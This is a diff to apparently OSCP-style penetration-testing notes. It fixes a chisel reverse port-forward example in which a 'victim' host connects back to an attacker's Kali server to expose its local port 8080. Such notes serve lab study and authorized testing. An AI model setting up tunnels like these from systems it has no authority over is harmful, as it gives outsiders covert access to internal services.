@@ -65,8 +65,8 @@ It is also possible to use chisel to expose a service only available on target m
 1. Start a chisel server
 (kali)./chisel server -p 12000 --reverse
 2. Connect back to our server from victim, also designate a port on out target system to forward to the local service
-(victim)./chisel 192.168.45.242:12000 R:8080:192.168.45.242:8080
-
-In the above setup, any traffic sent to 
+(victim)./chisel client 192.168.45.242:12000 R:8085:127.0.0.1:8080
+./chisel client <server_ip>:<server_port> R:<kali-port>:127.0.0.1:<victim_port>
+In the above setup, any traffic sent to kali-127.0.0.1:8085 will be tunneled to victim-127.0.0.1:8080
 ```
 Note: Ligolo-ng rarely fails and Chisel is the most modern and used one amongst the taught tools, if sadly any other tools is needed, refer to https://academy.hackthebox.com/app/module/158
